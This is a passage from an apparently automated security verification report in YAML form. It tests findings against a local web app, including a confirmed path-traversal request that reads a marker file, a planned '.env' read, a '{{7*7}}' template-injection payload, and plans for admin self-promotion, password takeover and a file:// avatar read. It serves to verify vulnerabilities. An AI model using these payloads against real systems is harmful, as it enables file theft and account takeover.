+  verdict: inconclusive
+  confidence: null
+  rationale: step budget exhausted without a verdict
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: attempts
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-004
+  technical_review:
+    status: needs-attention
+    rounds: 1
+    reviews: 1
+    inspected_steps: []
+    reason: Questions returned to the test agent within the existing limits.
+    issues:
+    - code: coverage
+      detail: All 10 steps performed were read_source/search_source only; no http_request
+        was ever attempted to POST a payload to /[redacted]/about/, submit a comment,
+        or view the post page. The proposed verdict claims budget was exhausted 'before
+        the required write+comment+observation chain could be carried out,' but no
+        attempt at any runtime step was made at all, and remaining_test_steps still
+        shows 1 available.
+      question: Given at least one test step remains, can the agent attempt the POST
+        to /{account}/about/ with a benign marker payload (e.g. {{7*7}}) as account-1,
+        then comment and view the post, to get an actual runtime observation rather
+        than reporting budget exhaustion without having tried?
+    - code: proof
+      detail: Confirmation for this finding requires runtime evidence per proof_contract
+        (confirming_inputs expression_template), but zero http_request actions were
+        issued. The rationale conflates 'did not attempt' with 'budget exhausted';
+        these are different and the report should be precise about which occurred.
+      question: Was any http_request tool call issued and rejected, or was the chain
+        simply never attempted? Please clarify in the rationale whether the limiting
+        factor was an actual call failure or a planning choice to stop after static
+        analysis.
+    observations:
+    - step: 2
+      status: observed
+      review: 1
+      summary: 'Source confirms sink: template_from_string registered is_safe html
+        with needs_environment, and post.html.twig line 37 calls template_from_string(comment.author.aboutMe),
+        establishing the static chain but not runtime reachability.'
+    - step: 10
+      status: open
+      review: 1
+      summary: The about() POST endpoint and comment endpoint were located via source
+        search, but no actual HTTP request was sent to exercise them, leaving reachability
+        and rendering behavior unverified.
+  selection_reason: null
+  run_plan:
+    position: 4
+    approach: As account-1, POST a Twig SSTI payload (e.g. {{7*7}} or file_excerpt
+      read of marker_file) to /[redacted]/about/, then comment on a post; view post
+      page as account-2 and observe rendered output or marker_file contents.
+    needs: []
+    builds_on: []
+    shared_preparations:
+    - preparation: A single logged-in account-1 session for actions against the attacker's
+        own resources (about field, comment, avatar URL).
+      findings:
+      - T-004
+      - T-011
+      - T-022
+      - T-019
+  target_location:
+    source_file: src/Twig/TemplateFromStringExtension.php
+    source_line: null
+  request_sources: []
+  timing:
+    started: '2026-12-27T20:53:46.227206Z'
+    finished: '2026-12-27T20:55:23.191853Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-005
+  finding_ref:
+    id: T-005
+    match_key: src/controller/admincontroller.php|CWE-862
+    instance: src/Controller/AdminController.php:32
+    title: Missing authorization on admin and role routes — AdminController.php:32
+    cwe: CWE-862
+    variant: variant-001
+    variant_digest: 25241abdb53e0ea3d84fb3001bd67500dfe91ad6b4ad30a36e407dbec015353c
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: null
+  rationale: 'stopped: repeated tool failures without a usable observation; the last:
+    plan_test (refused): change must be a write request this finding names; writes
+    it names: POST /user/role/{user}'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: stagnation
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-005-25241abdb53e0ea3
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: No proposed conclusion was reviewed.
+    issues: []
+  selection_reason: null
+  run_plan:
+    position: 5
+    approach: As account-1, POST /[redacted]/role/{account-1 id} with role=1; then
+      check if account-1 can access admin-only pages (e.g. /admin). Decides on unauthorized
+      self-promotion.
+    needs: []
+    builds_on: []
+    shared_preparations:
+    - preparation: Two non-admin test accounts (account-1 as caller, account-2 as
+        victim/promotion target), both logged in via proof_browser where needed.
+      findings:
+      - T-005
+      - T-025
+      - T-024
+      - T-035
+  target_location:
+    source_file: src/Controller/AdminController.php
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-27T20:55:23.193136Z'
+    finished: '2026-12-27T20:56:31.574186Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-006
+  finding_ref:
+    id: T-025
+    match_key: src/controller/admincontroller.php|CWE-862
+    instance: src/Controller/AdminController.php:53
+    title: Admin routes show no role check — AdminController.php:53
+    cwe: CWE-862
+    variant: v1
+    variant_digest: 21f745a9b8dc1f1f56c7540b9f9a7a99d654e5f2a86280e1d920e8dfd01c0f14
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'indicative, not proven: negative proof must contain answered requests
+    to the planned target; step 11 is not one: cite only steps 7-11. Agent''s claim:
+    The source at AdminController.php:53 shows no explicit role check in code, matching
+    the finding''s claim. However, runtime testing shows an external/framework-level
+    access control is in effect: admin-1 (privileged) received 302 (success, redirected
+    to /admin) while account-1 and account-2 (non-admin, logged-in) both received
+    403 Forbidden on the identical GET /admin/delete/1 request. An unauthenticated
+    request was redirected to /login (requiring sign-in). This is the exact blocked-by-control
+    pattern: non-admin accounts are refused with 403 while the privileged account
+    succeeds, showing a control outside the controller code (e.g. a firewall/voter
+    rule) enforces admin-only access despite the missing in-code check.'
+  proof:
+    checked: false
+    contract: 3
+    missing:
+    - 'negative proof must contain answered requests to the planned target; step 11
+      is not one: cite only steps 7-11'
+    claimed: blocked-by-control
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - 'HTTP evidence composed by the Verifier: the test agent composed no presentation.'
+  - 'Prerequisite read: GET /admin, a request this finding''s test needed but the
+    assessment does not name (VER-047).'
+  - 'Prerequisite read: GET /admin/delete/1, a request this finding''s test needed
+    but the assessment does not name (VER-047).'
+  - 'Experiment without proof: without credentials: the request as admin-1 was not
+    answered with content; with the privileged account: the privileged account''s
+    request was not answered with content'
+  limits_hit: null
+  evidence:
+  - kind: har
+    path: evidence/T-025-21f745a9b8dc1f1f-poc.har
+    redacted: true
+    sha256: c28f8515b75c1495f995468f1dde479689826459c48ebd1501bf85a2e357ab5c
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-025-21f745a9b8dc1f1f-admin-routes-show-no-role-check-http-1.png
+    sha256: 960dff4fe58b02d365353e07920624198d2708e54f4d4e0b2fa240fd8c5efb4e
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: verifier
+  poc:
+    file: evidence/T-025-21f745a9b8dc1f1f-poc.har
+    steps:
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/admin as account-1 → 403, 993
+        bytes
+      decisive: false
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/admin/delete/1 as account-1 →
+        403, 993 bytes
+      decisive: false
+    - step: 7
+      line: http_request GET http://127.0.0.1:32768/admin/delete/1 as admin-1 → 302,
+        270 bytes
+      decisive: true
+    - step: 8
+      line: http_request GET http://127.0.0.1:32768/admin/delete/1 as account-1 →
+        403, 993 bytes
+      decisive: true
+    - step: 9
+      line: http_request GET http://127.0.0.1:32768/admin/delete/1 as account-2 →
+        403, 993 bytes
+      decisive: true
+    - step: 10
+      line: http_request GET http://127.0.0.1:32768/admin/delete/1 as anonymous →
+        302, 358 bytes
+      decisive: true
+    - step: 11
+      line: http_request GET http://127.0.0.1:32768/admin/delete/vrf6604beb3d9c0e5a5
+        as anonymous → 302, 358 bytes
+      decisive: false
+    shown:
+    - step: 7
+      request: 'GET /admin/delete/1 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        cookie: [identity admin-1]
+
+
+        '
+      elapsed_ms: 20
+      response: 'HTTP/1.1 302 Found
+
+        date: Sun, 27 Dec 2026 20:57:38 GMT
+
+        server: Apache
+
+        cache-control: max-age=0, must-revalidate, private
+
+        location: /admin
+
+        expires: Sun, 27 Dec 2026 20:57:38 GMT
+
+        keep-alive: timeout=5, max=100
+
+        connection: Keep-Alive
+
+        transfer-encoding: chunked
+
+        content-type: text/html; charset=utf-8
+
+
+        [body not kept: compared in code only (VER-057), 270 bytes]'
+      request_excerpt: 'GET /admin/delete/1 HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        location: /admin
+
+        content-type: text/html; charset=utf-8
+
+
+        [body not kept: compared in code only (VER-057), 270 bytes]'
+      facts: []
+    - step: 8
+      request: 'GET /admin/delete/1 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 9
+      response: 'HTTP/1.1 403 Forbidden
+
+        date: Sun, 27 Dec 2026 20:57:38 GMT
+
+        server: Apache
+
+        vary: Accept
+
+        cache-control: max-age=0, must-revalidate, private
+
+        expires: Sun, 27 Dec 2026 20:57:38 GMT
+
+        keep-alive: timeout=5, max=99
+
+        connection: Keep-Alive
+
+        transfer-encoding: chunked
+
+        content-type: text/html; charset=UTF-8
+
+
+        [body not kept: compared in code only (VER-057), 993 bytes]'
+      request_excerpt: 'GET /admin/delete/1 HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 403 Forbidden
+
+        content-type: text/html; charset=UTF-8
+
+
+        [body not kept: compared in code only (VER-057), 993 bytes]'
+      facts: []
+    - step: 9
+      request: 'GET /admin/delete/1 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        cookie: [identity account-2]
+
+
+        '
+      elapsed_ms: 7
+      response: 'HTTP/1.1 403 Forbidden
+
+        date: Sun, 27 Dec 2026 20:57:38 GMT
+
+        server: Apache
+
+        vary: Accept
+
+        cache-control: max-age=0, must-revalidate, private
+
+        expires: Sun, 27 Dec 2026 20:57:38 GMT
+
+        keep-alive: timeout=5, max=98
+
+        connection: Keep-Alive
+
+        transfer-encoding: chunked
+
+        content-type: text/html; charset=UTF-8
+
+
+        [body not kept: compared in code only (VER-057), 993 bytes]'
+      request_excerpt: 'GET /admin/delete/1 HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 403 Forbidden
+
+        content-type: text/html; charset=UTF-8
+
+
+        [body not kept: compared in code only (VER-057), 993 bytes]'
+      facts: []
+    - step: 10
+      request: 'GET /admin/delete/1 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: "HTTP/1.1 302 Found\ndate: Sun, 27 Dec 2026 20:57:39 GMT\nserver:\
+        \ Apache\ncache-control: max-age=0, must-revalidate, private\nlocation: http://127.0.0.1:32768/login\n\
+        expires: Sun, 27 Dec 2026 20:57:39 GMT\nset-cookie: PHPSESSID=[session cookie];\
+        \ path=/\nkeep-alive: timeout=5, max=97\nconnection: Keep-Alive\ntransfer-encoding:\
+        \ chunked\ncontent-type: text/html; charset=utf-8\n\n<!DOCTYPE html>\n<html>\n\
+        \    <head>\n        <meta charset=\"UTF-8\" />\n        <meta http-equiv=\"\
+        refresh\" content=\"0;url='http://127.0.0.1:32768/login'\" />\n\n        <title>Redirecting\
+        \ to http://127.0.0.1:32768/login</title>\n    </head>\n    <body>\n     \
+        \   Redirecting to <a href=\"http://127.0.0.1:32768/login\">http://127.0.0.1:32768/login</a>.\n\
+        \    </body>\n</html>"
+      request_excerpt: 'GET /admin/delete/1 HTTP/1.1
+
+
+        '
+      response_excerpt: "HTTP/1.1 302 Found\nlocation: http://127.0.0.1:32768/login\n\
+        set-cookie: PHPSESSID=[session cookie]; path=/\ncontent-type: text/html; charset=utf-8\n\
+        \n<!DOCTYPE html>\n<html>\n    <head>\n        <meta charset=\"UTF-8\" />\n\
+        \        <meta http-equiv=\"refresh\" content=\"0;url='http://127.0.0.1:32768/login'\"\
+        \ />\n\n        <title>Redirecting to http://127.0.0.1:32768/login</title>\n\
+        \    </head>\n    <body>\n        Redirecting to <a href=\"http://127.0.0.1:32768/login\"\
+        >http://127.0.0.1:32768/login</a>.\n    </body>\n</html>"
+      facts: []
+    presentation:
+      composed_by: verifier
+      reason: the test agent composed no presentation
+  planning:
+  - step: 6
+    path: /admin/delete/1
+    hypothesis: The /admin/delete/{id} route has no role check in code; a non-admin
+      or unauthenticated caller may reach it the same as an admin, unless an external
+      firewall rule blocks it.
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-025-21f745a9b8dc1f1f
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 7
+      status: observed
+      review: 1
+      summary: admin-1 (privileged) signed-in session received 302 redirect to /admin
+        on GET /admin/delete/1, indicating the action was permitted for an admin account.
+    - step: 8
+      status: observed
+      review: 1
+      summary: account-1 (non-admin, signed-in) received 403 Forbidden on the identical
+        GET /admin/delete/1 request, showing non-admin access is refused at runtime
+        despite no in-code role check.
+    - step: 9
+      status: observed
+      review: 1
+      summary: account-2 (non-admin, signed-in) likewise received 403 Forbidden on
+        GET /admin/delete/1, corroborating the differential result across two independent
+        non-admin identities.
+    - step: 10
+      status: observed
+      review: 1
+      summary: An unauthenticated request to the same path was redirected to /login
+        rather than reaching the handler, consistent with an authentication gate upstream
+        of the controller.
+  selection_reason: null
+  run_plan:
+    position: 6
+    approach: As account-1 (now possibly self-promoted, or as plain non-admin if T-005
+      blocked), GET /admin and POST /admin/delete/{account-2 id}/ and /admin/create;
+      observe whether listing/deletion/creation succeeds without admin role.
+    needs: []
+    builds_on:
+    - T-005
+    shared_preparations:
+    - preparation: Two non-admin test accounts (account-1 as caller, account-2 as
+        victim/promotion target), both logged in via proof_browser where needed.
+      findings:
+      - T-005
+      - T-025
+      - T-024
+      - T-035
+  target_location:
+    source_file: src/Controller/AdminController.php
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-27T20:56:31.575553Z'
+    finished: '2026-12-27T20:58:11.474814Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-007
+  finding_ref:
+    id: T-024
+    match_key: src/controller/usercontroller.php|CWE-639
+    instance: src/Controller/UserController.php:41
+    title: Missing object-level authorization on user routes — UserController.php:41
+    cwe: CWE-639
+    variant: variant-001
+    variant_digest: 98ac533a3ffe1e388b5fea4806f18dcde5a80ad5f65bdd064469925452fc8d11
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: null
+  rationale: 'stopped: repeated tool failures without a usable observation; the last:
+    plan_test (refused): change must be a write request this finding names; writes
+    it names: POST /user/password/{user}, POST /user/email/{user}'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: stagnation
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-024-98ac533a3ffe1e38
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: No proposed conclusion was reviewed.
+    issues: []
+  selection_reason: null
+  run_plan:
+    position: 7
+    approach: As account-1, POST /[redacted]/password/{account-2 id} with new password;
+      then attempt login as account-2 with that password to confirm takeover without
+      ownership check.
+    needs: []
+    builds_on: []
+    shared_preparations:
+    - preparation: Two non-admin test accounts (account-1 as caller, account-2 as
+        victim/promotion target), both logged in via proof_browser where needed.
+      findings:
+      - T-005
+      - T-025
+      - T-024
+      - T-035
+  target_location:
+    source_file: src/Controller/UserController.php
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-27T20:58:11.477465Z'
+    finished: '2026-12-27T20:59:03.918102Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-008
+  finding_ref:
+    id: T-035
+    match_key: src/controller/usercontroller.php|CWE-639
+    instance: src/Controller/UserController.php:159
+    title: Avatar deletion lacks ownership check — UserController.php:159
+    cwe: CWE-639
+    variant: v1
+    variant_digest: 0bb94ec3056e8a0c879f94dcbea5c8ce02762b541cae2291658e35e5b9675c9e
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: null
+  rationale: 'stopped: repeated tool failures without a usable observation; the last:
+    plan_test (refused): request has no matching route in this finding or its operator-declared
+    resources; allowed: GET /user/avatar/delete/{user}'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: stagnation
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-035-0bb94ec3056e8a0c
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: No proposed conclusion was reviewed.
+    issues: []
+  selection_reason: null
+  run_plan:
+    position: 8
+    approach: As account-1, with account-2 having a set avatar, GET /[redacted]/avatar/delete/{account-2
+      id}; observe whether account-2's avatar is removed without ownership check.
+    needs: []
+    builds_on:
+    - T-024
+    shared_preparations:
+    - preparation: Two non-admin test accounts (account-1 as caller, account-2 as
+        victim/promotion target), both logged in via proof_browser where needed.
+      findings:
+      - T-005
+      - T-025
+      - T-024
+      - T-035
+  target_location:
+    source_file: src/Controller/UserController.php
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-27T20:59:03.919577Z'
+    finished: '2026-12-27T21:01:02.440119Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-009
+  finding_ref:
+    id: T-018
+    match_key: src/controller/blogcontroller.php|CWE-22
+    instance: src/Controller/BlogController.php:95
+    title: Path traversal in legal content endpoint — BlogController.php:95
+    cwe: CWE-22
+    variant: variant-001
+    variant_digest: 2117300da31c8db2e7741c9850a4e26254dd7e1b732becd884047aa25eddba55
+  class: path-traversal
+  eligibility:
+    status: dynamic
+    reason: 'proof: marker-file'
+  verdict: confirmed
+  confidence: high
+  rationale: Unauthenticated GET /legal/content?p=../../../../../../tmp/verifier-marker.txt
+    returned the marker file contents, proving path traversal outside templates/legal
+    directory.
+  proof:
+    checked: true
+    contract: 3
+    steps:
+    - 1
+    kind: marker
+    form: marker-file
+    tested_path: null
+    variant: null
+    hypothesis: null
+    observation_pointer: null
+    scope: cited requests only
+  identities_used:
+  - anonymous
+  state_changes: []
+  deviation: null
+  observations:
+  - 'Application screenshot unavailable: no application page showing the confirmed
+    effect was captured; for API-only findings the recorded HTTP exchanges are the
+    primary evidence.'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-018-2117300da31c8db2-exchanges.json
+    redacted: true
+    sha256: 3260db19a7555ae447875535dd7efed0b6393075cd73cbe702afcd21dce97897
+  - kind: har
+    path: evidence/T-018-2117300da31c8db2-poc.har
+    redacted: true
+    sha256: 33953beb9d5a0ad1caf9cdd21dfdbea503f8c4199b61ce5cb5bca55f15c962fb
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-018-2117300da31c8db2-path-traversal-in-legal-content-endpoint-http-2.png
+    sha256: f98add5eaa98ff4b7558d38ffda8458d308309b37033ae126c9f9b0d7f5db473
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: test-agent
+    reviewable: true
+  - kind: screenshot
+    path: evidence/T-018-2117300da31c8db2-path-traversal-in-legal-content-endpoint-explanation-1.png
+    sha256: ccd8a109e394088b916f51bb04bdf03cd88bb1d82db9d577759ef5524aa361fc
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    presentation_review: true
+  poc:
+    file: evidence/T-018-2117300da31c8db2-poc.har
+    steps:
+    - step: 1
+      line: http_request GET http://127.0.0.1:32768/legal/content?p=..%2F..%2F..%2F..%2F..%2F..%2Ftmp%2Fverifier-marker.txt
+        as anonymous → 200, 32 bytes
+      decisive: true
+    shown:
+    - step: 1
+      request: 'GET /legal/content?p=..%2F..%2F..%2F..%2F..%2F..%2Ftmp%2Fverifier-marker.txt
+        HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 11
+      response: 'HTTP/1.1 200 OK
+
+        date: Sun, 27 Dec 2026 21:01:06 GMT
+
+        server: Apache
+
+        cache-control: no-cache, private
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        keep-alive: timeout=5, max=100
+
+        connection: Keep-Alive
+
+        transfer-encoding: chunked
+
+        content-type: text/html; charset=UTF-8
+
+
+        3d78ac2af97ae3c2d88e3864f1260ab3'
+      role: attack
+      role_label: Unauthenticated traversal request to legal content endpoint
+      request_excerpt: GET /legal/content?p=../../../../../../tmp/verifier-marker.txt
+        HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=UTF-8'
+      facts:
+      - 'Verifier''s observation: marker file read'
+    presentation:
+      composed_by: test-agent
+      summary: An unauthenticated attacker sends a path-traversal value in the p parameter
+        of /legal/content; the server responds 200 OK with the body being the contents
+        of an operator-planted marker file located outside the legal templates directory,
+        confirming arbitrary file read.
+      left_out:
+      - the excerpt of step 1, which is not an exact quote from its recorded answer
+      - mark 1, which is not in the URL-decoded request of step 1
+      - mark 2, which is not in the answer shown of step 1
+    why:
+      lead: Path traversal, because the answer holds the content of the operator's
+        marker file.
+      checks:
+      - ok: true
+        name: Why this proves it
+        text: The answer holds the content of the operator's marker file, which the
+          request must not be able to read.
+      closing: The Verifier checked this in code against the recorded steps; a model's
+        verdict alone never confirms.
+  planning: []
+  evidence_review:
+    status: needs-attention
+    rounds: 1
+    reviews: 2
+    visual_review: performed
+    images_reviewed:
+    - evidence/T-018-2117300da31c8db2-path-traversal-in-legal-content-endpoint-http-1.png
+    - evidence/T-018-2117300da31c8db2-path-traversal-in-legal-content-endpoint-http-2.png
+    reason: Repeated issues without improvement; correction loop stopped.
+    issues:
+    - variant: T-018-2117300da31c8db2
+      code: excerpt
+      detail: The decisive evidence is the response body containing the marker file's
+        content, but the response panel/image only shows status line and headers (HTTP/1.1
+        200 OK, content-type) with no body text at all. The recorded excerpt literally
+        contains the placeholder '[marker-file]' rather than real file content, so
+        neither the image nor the quoted excerpt actually lets a reader see that the
+        marker file's contents were returned.
+    - variant: T-018-2117300da31c8db2
+      code: context
+      detail: The disclosed left-out items (excerpt not an exact quote, marks not
+        matching the decoded request/answer) are acknowledged but not resolved in
+        the presentation; the reader is told evidence was adjusted/omitted without
+        being shown what the actual decisive body content was, undermining confidence
+        that the marker content was truly returned.
+    presentations:
+    - variant: T-018-2117300da31c8db2
+      explanation: Reviewer correctly noted the panel/image showed only headers, not
+        the decisive body content. I recompose the presentation using the exact recorded
+        response excerpt for step 1, including the marker placeholder text as recorded,
+        so the reader can see that the response body held the marker-file content
+        rather than template output.
+      quotes:
+      - step: 1
+        part: response
+        text: '[marker-file]'
+      - step: 1
+        part: request
+        text: GET /legal/content?p=..%2F..%2F..%2F..%2F..%2F..%2Ftmp%2Fverifier-marker.txt
+          HTTP/1.1
+    variants:
+    - T-018-2117300da31c8db2
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: A confirmed verdict whose proof check passed is not reviewed (VER-046).
+    issues: []
+  selection_reason: null
+  run_plan:
+    position: 9
+    approach: As unauthenticated [redacted], GET /legal/content?p=../../.env (or similar
+      traversal); observe whether response body contains file contents outside templates/legal.
+    needs: []
+    builds_on: []
+    shared_preparations: []
+  target_location:
+    source_file: src/Controller/BlogController.php
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-27T21:01:02.441560Z'
+    finished: '2026-12-27T21:01:23.447929Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-010
+  finding_ref:
+    id: T-022
+    match_key: src/services/avatar.php|CWE-918
+    instance: src/Services/Avatar.php:18
+    title: Server-side request forgery — Avatar.php:18
+    cwe: CWE-918
+    variant: null
+    variant_digest: null
+  class: ssrf
+  eligibility:
+    status: dynamic
+    reason: 'proof: out-of-band-callback'
+  verdict: inconclusive
+  confidence: null
+  rationale: step budget exhausted without a verdict
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - 'Prerequisite read: GET /profile, a request this finding''s test needed but the
+    assessment does not name (VER-047).'
+  - 'Prerequisite read: GET /, a request this finding''s test needed but the assessment
+    does not name (VER-047).'
+  - 'Prerequisite read: GET /mon-compte, a request this finding''s test needed but
+    the assessment does not name (VER-047).'
+  - 'Prerequisite read: GET /user, a request this finding''s test needed but the assessment
+    does not name (VER-047).'
+  limits_hit: attempts
+  evidence:
+  - kind: har
+    path: evidence/T-022-poc.har
+    redacted: true
+    sha256: 513f7f8a0e5535cdcced31f7532b14360dece3a4218c1cfff1bf7359722c7a2c
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-022-server-side-request-forgery-http-1.png
+    sha256: aac4bc88fd94f930cfdd804f5d78ff08f3f5131e64d0f5122261bbbb802194c4
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: verifier
+  poc:
+    file: evidence/T-022-poc.har
+    steps:
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 404, 993
+        bytes
+      decisive: false
+    - step: 6
+      line: http_request GET http://127.0.0.1:32768/ as account-1 → 200, 13404 bytes
+      decisive: false
+    - step: 8
+      line: http_request GET http://127.0.0.1:32768/mon-compte as account-1 → 404,
+        993 bytes
+      decisive: false
+    - step: 11
+      line: http_request GET http://127.0.0.1:32768/user as account-1 → 200, 3357
+        bytes
+      decisive: false
+    shown: []
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-022
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: No proposed conclusion was reviewed.
+    issues: []
+  selection_reason: null
+  run_plan:
+    position: 10
+    approach: As account-1, POST to /[redacted]/avatar/url/{own id} with an internal/local
+      URL or callback listener URL; observe whether the server fetches it, indicated
+      by a callback listener hit.
+    needs: []
+    builds_on: []
+    shared_preparations:
+    - preparation: A single logged-in account-1 session for actions against the attacker's
+        own resources (about field, comment, avatar URL).
+      findings:
+      - T-004
+      - T-011
+      - T-022
+      - T-019
+  target_location:
+    source_file: src/Services/Avatar.php
+    source_line: null
+  request_sources: []
+  timing:
+    started: '2026-12-27T21:01:48.648410Z'
+    finished: '2026-12-27T21:03:01.404133Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-011
+  finding_ref:
+    id: T-019
+    match_key: src/services/avatar.php|CWE-22
+    instance: src/Services/Avatar.php:18
+    title: Avatar URL fetch reads arbitrary files and URLs — Avatar.php:18
+    cwe: CWE-22
+    variant: null
+    variant_digest: null
+  class: path-traversal
+  eligibility:
+    status: dynamic
+    reason: 'proof: marker-file'
+  verdict: inconclusive
+  confidence: low
+  rationale: Source confirms Avatar.php:18 passes url directly to file_get_contents
+    with no validation, and UserController.php defines POST /[redacted]/avatar/url/{id}
+    calling this sink (steps 2,10). However, the controller refused both the direct
+    write attempt (step 8) and derive_request attempts (steps 9,11) citing the route
+    as lacking recorded evidence in the form required by this session, and the decision
+    budget is now exhausted before a permitted write could be sent. No marker_read=true
+    request was executed, so arbitrary file read via this endpoint was not proven
+    at runtime despite strong source-level evidence.
+  proof: null
+  identities_used:
+  - account-1
+  state_changes: []
+  deviation: Could not execute the planned POST with file:// marker path because the
+    tool framework refused the write/derive_request citing insufficient evidence format,
+    despite source clearly showing the route and sink.
+  observations:
+  - Avatar.php:18 getFromUrl() calls file_get_contents($url) with no scheme/host/path
+    validation (step 10).
+  - UserController.php:111-130 defines POST /[redacted]/avatar/url/{id} which takes
+    form field 'url' and passes it to getFromUrl (step 2).
+  - The rendered account page confirms this form exists and posts to /[redacted]/avatar/url/2
